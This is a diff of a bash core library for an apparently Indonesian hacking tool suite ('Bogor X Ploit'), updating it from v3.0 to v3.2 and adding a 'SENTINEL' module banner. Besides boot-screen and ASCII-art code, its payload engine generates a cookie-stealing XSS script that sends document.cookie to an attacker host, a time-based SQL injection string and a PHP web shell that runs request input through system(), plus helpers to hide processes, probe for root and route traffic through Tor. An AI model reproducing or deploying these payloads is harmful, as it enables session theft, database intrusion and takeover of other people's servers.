@@ -1,26 +1,37 @@
 #!/usr/bin/env bash
 # ============================================
-#   BXP CORE LIBRARY v3.0 (Cinematic + Auto-Dep + jq)
+#   BXP CORE LIBRARY v3.2 (Cinematic + Sentinel)
 #   By Bogor X Ploit x Ijul v2.0
 # ============================================
 
 export C='\033[0;36m'; export B='\033[0;34m'; export W='\033[1;37m'
 export R='\033[0;31m'; export Y='\033[1;33m'; export G='\033[0;32m'; export N='\033[0m'
 
-# --- 0. AUTO-INSTALL ENGINE (PATCH IJUL) ---
+# --- 0. AUTO-CLEAN PROXY ENGINE ---
+bxp_check_proxy() {
+    if [[ "$http_proxy" == *"127.0.0.1"* ]] || [[ "$https_proxy" == *"127.0.0.1"* ]]; then
+        local port=$(echo "$http_proxy" | grep -oE '[0-9]+$')
+        [ -z "$port" ] && port=$(echo "$https_proxy" | grep -oE '[0-9]+$')
+        if [ -n "$port" ] && timeout 1 bash -c "echo > /dev/tcp/127.0.0.1/$port" 2>/dev/null; then
+            return 0
+        else
+            unset http_proxy https_proxy ALL_PROXY HTTP_PROXY HTTPS_PROXY
+        fi
+    fi
+}
+bxp_check_proxy
+
+# --- 1. AUTO-INSTALL ENGINE ---
 bxp_require() {
     local cmds=("$@")
     local missing=()
-    
     for cmd in "${cmds[@]}"; do
         if ! command -v "$cmd" >/dev/null 2>&1 && ! type -P "$cmd" >/dev/null 2>&1; then
             missing+=("$cmd")
         fi
     done
-
     if [ ${#missing[@]} -eq 0 ]; then return 0; fi
 
-    # Install diam-diam tanpa nampilin error
     if [ -n "$PREFIX" ] && echo "$PREFIX" | grep -qi "com.termux"; then
         pkg update -y >/dev/null 2>&1
         for pkg in "${missing[@]}"; do
@@ -41,7 +52,7 @@ bxp_require() {
     fi
 }
 
-# --- 1. PROXY INTERCEPTOR ENGINE ---
+# --- 2. PROXY INTERCEPTOR ENGINE ---
 bxp_curl() {
     if [ -f "$HOME/.vpn_state" ] || [ -f "./.vpn_state" ] || pgrep -x tor >/dev/null 2>&1; then
         command curl -s -x socks5h://127.0.0.1:9050 "$@"
@@ -50,51 +61,26 @@ bxp_curl() {
     fi
 }
 
-# --- 2. Network Engine ---
+# --- 3. NETWORK & ENCODER ---
 bxp_http_request() {
     local url="$1"; local payload="$2"
     local user_agent="Mozilla/5.0 (Windows NT 10.0; Win64; x64) BXP-Engine/2.0"
     local response_time
     response_time=$(bxp_curl -A "$user_agent" --max-time 5 -o /dev/null -w "%{time_total}" "${url}${payload}" 2>/dev/null)
-    if [ -z "$response_time" ] || [ "$response_time" = "0.000000" ]; then
-        echo "TIMEOUT/ERROR"
-    else
-        echo "$response_time"
-    fi
+    if [ -z "$response_time" ] || [ "$response_time" = "0.000000" ]; then echo "TIMEOUT/ERROR"; else echo "$response_time"; fi
 }
-
-# --- 3. Encoder Engine ---
 bxp_encode_b64() { echo -n "$1" | base64 | tr -d '\n'; }
-bxp_encode_hex() {
-    if command -v xxd >/dev/null 2>&1; then
-        echo -n "$1" | xxd -p | tr -d '\n'
-    else
-        echo -n "$1" | od -An -tx1 | tr -d ' \n'
-    fi
-}
-bxp_encode_url() { 
-    echo -n "$1" | python3 -c "import sys, urllib.parse; print(urllib.parse.quote(sys.stdin.read()))" 2>/dev/null || echo "$1"; 
-}
+bxp_encode_hex() { if command -v xxd >/dev/null 2>&1; then echo -n "$1" | xxd -p | tr -d '\n'; else echo -n "$1" | od -An -tx1 | tr -d ' \n'; fi; }
+bxp_encode_url() { echo -n "$1" | python3 -c "import sys, urllib.parse; print(urllib.parse.quote(sys.stdin.read()))" 2>/dev/null || echo "$1"; }
 
-# --- 4. Payload Engine ---
+# --- 4. PAYLOAD & SYSTEM ENGINE ---
 bxp_gen_xss() { local host="$1" proto="${2:-http}"; echo "<script>new Image().src='${proto}://${host}:2010/?c='+encodeURIComponent(document.cookie);</script>"; }
 bxp_gen_sqli() { [[ "$1" =~ ^[0-9]+$ ]] || return 1; echo "1' AND (SELECT 1 FROM (SELECT SLEEP($1))a)-- -"; }
 bxp_gen_php_shell() { echo "<?php if(isset(\$_REQUEST['c'])){ system(\$_REQUEST['c']); } ?>"; }
+bxp_hide_process() { local cmd="$1"; nohup bash -c "$cmd" >/dev/null 2>&1 & disown 2>/dev/null || true; }
+bxp_check_root() { if [ "$(id -u)" -eq 0 ]; then echo "Root"; else if command -v su >/dev/null 2>&1 && timeout 3 su -c id >/dev/null 2>&1; then echo "Root (su available)"; else echo "Non-Root"; fi; fi }
 
-# --- 5. System Engine ---
-bxp_hide_process() {
-    local cmd="$1"
-    nohup bash -c "$cmd" >/dev/null 2>&1 &
-    disown 2>/dev/null || true
-}
-
-bxp_check_root() {
-    if [ "$(id -u)" -eq 0 ]; then echo "Root"; else
-        if command -v su >/dev/null 2>&1 && timeout 3 su -c id >/dev/null 2>&1; then echo "Root (su available)"; else echo "Non-Root"; fi
-    fi
-}
-
-# --- 6. BXP BOOT SEQUENCE ENGINE (CINEMATIC) ---
+# --- 5. BXP BOOT SEQUENCE ENGINE ---
 bxp_boot_sequence() {
     local TOOL_NAME="$1"
     local IS_FRESH_INSTALL="${2:-0}"
@@ -102,7 +88,6 @@ bxp_boot_sequence() {
     local IS_ROOT=0
     local ENV_TYPE="Unknown"
     
-    # Tambahin jq ke dependency
     bxp_require "openssl" "curl" "ping" "awk" "grep" "jq"
     
     if [ "$(id -u)" -eq 0 ]; then IS_ROOT=1
@@ -120,37 +105,16 @@ bxp_boot_sequence() {
     local msg_track="Hiding process tracks..."
     
     case "$TOOL_NAME" in
-        "SHADOW LINEAGE")
-            msg_stealth="Awakening the shadows..."
-            msg_track="Loading native wordlist..."
-            ;;
-        "PULSE CHECK")
-            msg_stealth="Calibrating pulse sensor..."
-            msg_track="Mapping TCP socket routes..."
-            ;;
-        "BLOODHOUND")
-            msg_stealth="Releasing the hound..."
-            msg_track="Sniffing target coordinates..."
-            ;;
-        "EXHUME DISGUISE")
-            msg_stealth="Applying stealth disguise..."
-            msg_track="Hiding process tracks..."
-            ;;
-        "RECLAIM CATCH")
-            msg_stealth="Entering promiscuous mode..."
-            msg_track="Sniffing mid-air packets..."
-            ;;
-        "CHOKE THE HUNTERS")
-            msg_stealth="Initializing packet interceptor..."
-            msg_track="Throttling connection..."
-            ;;
+        "SHADOW LINEAGE") msg_stealth="Awakening the shadows..."; msg_track="Loading native wordlist..." ;;
+        "PULSE CHECK") msg_stealth="Calibrating pulse sensor..."; msg_track="Mapping TCP socket routes..." ;;
+        "BLOODHOUND") msg_stealth="Releasing the hound..."; msg_track="Sniffing target coordinates..." ;;
+        "SENTINEL") msg_stealth="Deploying sentinel nodes..."; msg_track="Analyzing network responses..." ;;
+        "EXHUME DISGUISE") msg_stealth="Applying stealth disguise..."; msg_track="Hiding process tracks..." ;;
+        "RECLAIM CATCH") msg_stealth="Entering promiscuous mode..."; msg_track="Sniffing mid-air packets..." ;;
+        "CHOKE THE HUNTERS") msg_stealth="Initializing packet interceptor..."; msg_track="Throttling connection..." ;;
     esac
 
-    if [ "$IS_FRESH_INSTALL" -eq 1 ]; then
-        echo -e "  ${Y}[*] ${msg_install}${N}"
-    else
-        echo -e "  ${Y}[*] ${msg_sync}${N}"
-    fi
+    if [ "$IS_FRESH_INSTALL" -eq 1 ]; then echo -e "  ${Y}[*] ${msg_install}${N}"; else echo -e "  ${Y}[*] ${msg_sync}${N}"; fi
     bxp_step_sleep_slow
     
     local BASH_VER=$(echo "$BASH_VERSION" | cut -d'(' -f1)
@@ -160,9 +124,7 @@ bxp_boot_sequence() {
     echo -ne "  ${Y}[*] Checking privilege level...${N}"; bxp_step_sleep
     if [ "$IS_ROOT" -eq 1 ]; then
         if [ "$ENV_TYPE" = "Termux" ]; then echo -e " ${G}[ ROOT - Android ]${N}"; else echo -e " ${G}[ ROOT - PC ]${N}"; fi
-    else
-        echo -e " ${R}[ NON-ROOT ]${N}"
-    fi
+    else echo -e " ${R}[ NON-ROOT ]${N}"; fi
 
     if [ "$IS_ROOT" -eq 1 ]; then
         if [ "$ENV_TYPE" = "Termux" ]; then
@@ -181,11 +143,7 @@ bxp_boot_sequence() {
     echo -e " ${G}[ OK ] Synchronized${N}"
     
     echo -ne "  ${Y}[*] Verifying proxy configuration...${N}"; bxp_step_sleep
-    if [ -n "$http_proxy" ] || [ -n "$https_proxy" ] || [ -f "$HOME/.vpn_state" ]; then 
-        echo -e " ${G}[ OK ] Detected${N}"
-    else 
-        echo -e " ${Y}[ WARN ] Direct Connection${N}"
-    fi
+    if [ -n "$http_proxy" ] || [ -n "$https_proxy" ] || [ -f "$HOME/.vpn_state" ]; then echo -e " ${G}[ OK ] Detected${N}"; else echo -e " ${Y}[ WARN ] Direct Connection${N}"; fi
 
     echo -ne "  ${Y}[*] Verifying storage permissions...${N}"; bxp_step_sleep
     if [ "$ENV_TYPE" = "Termux" ]; then
@@ -198,21 +156,14 @@ bxp_boot_sequence() {
     echo -e " ${G}[ OK ]${N}"
 
     echo -ne "  ${Y}[*] Allocating memory...${N}"; bxp_step_sleep
-    if [ -f /proc/meminfo ]; then
-        MEM_AVAIL=$(grep MemAvailable /proc/meminfo | awk '{print $2}'); MEM_MB=$((MEM_AVAIL / 1024))
-        echo -e " ${G}[ OK ] ${MEM_MB} MB${N}"
-    else
-        echo -e " ${Y}[ WARN ] Limited${N}"
-    fi
+    if [ -f /proc/meminfo ]; then MEM_AVAIL=$(grep MemAvailable /proc/meminfo | awk '{print $2}'); MEM_MB=$((MEM_AVAIL / 1024)); echo -e " ${G}[ OK ] ${MEM_MB} MB${N}"; else echo -e " ${Y}[ WARN ] Limited${N}"; fi
 
     echo -ne "  ${Y}[*] Pinging 8.8.8.8 ...${N}"; bxp_step_sleep
     local PING_START=$(date +%s%3N)
     if ping -c 4 -W 2 8.8.8.8 >/dev/null 2>&1; then
         local PING_END=$(date +%s%3N); local PING_TIME=$((PING_END - PING_START))
         echo -e " ${G}[ OK ] Connected (${PING_TIME}ms)${N}"
-    else
-        echo -e " ${R}[ FAIL ] Offline${N}"
-    fi
+    else echo -e " ${R}[ FAIL ] Offline${N}"; fi
 
     echo -ne "  ${Y}[*] Initializing core processes...${N}"; bxp_step_sleep
     PROC_COUNT=$(ps -A 2>/dev/null | wc -l)
@@ -222,12 +173,11 @@ bxp_boot_sequence() {
     echo -e " ${G}[ OK ]${N}"
 
     local END_TIME=$(date +%s%3N); local ELAPSED=$((END_TIME - START_TIME))
-    
     echo -e "  ${G}[ SUCCESS ]${N} LAUNCHING ${W}${TOOL_NAME}${N}"; bxp_step_sleep_slow
     echo -e "  ${G}[+] Module ready. (${ELAPSED}ms)${N}"
 }
 
-# --- 7. HEADER ASCII ENGINE ---
+# --- 6. HEADER ASCII ENGINE ---
 bxp_ascii_title() {
     local title="$1"; clear; sleep 0.2
     case "$title" in
@@ -336,6 +286,16 @@ ASCII
 ██╔══██╗██║     ██║   ██║██║   ██║██║  ██║██╔══██║██║   ██║██║   ██║██║╚██╗██║██║  ██║
 ██████╔╝███████╗╚██████╔╝╚██████╔╝██████╔╝██║  ██║╚██████╔╝╚██████╔╝██║ ╚████║██████╔╝
 ╚═════╝ ╚══════╝ ╚═════╝  ╚═════╝ ╚═════╝ ╚═╝  ╚═╝ ╚═════╝  ╚═════╝ ╚═╝  ╚═══╝╚═════╝ 
+ASCII
+            echo -e "\033[0m\n" ;;
+        "SENTINEL")
+            echo -e "\033[38;2;200;200;200m"; cat <<'ASCII'
+███████╗███████╗███╗   ██╗████████╗██╗███╗   ██╗███████╗██╗     
+██╔════╝██╔════╝████╗  ██║╚══██╔══╝██║████╗  ██║██╔════╝██║     
+███████╗█████╗  ██╔██╗ ██║   ██║   ██║██╔██╗ ██║█████╗  ██║     
+╚════██║██╔══╝  ██║╚██╗██║   ██║   ██║██║╚██╗██║██╔══╝  ██║     
+███████║███████╗██║ ╚████║   ██║   ██║██║ ╚████║███████╗███████╗
+╚══════╝╚══════╝╚═╝  ╚═══╝   ╚═╝   ╚═╝╚═╝  ╚═══╝╚══════╝╚══════╝
 ASCII
             echo -e "\033[0m\n" ;;
         *)
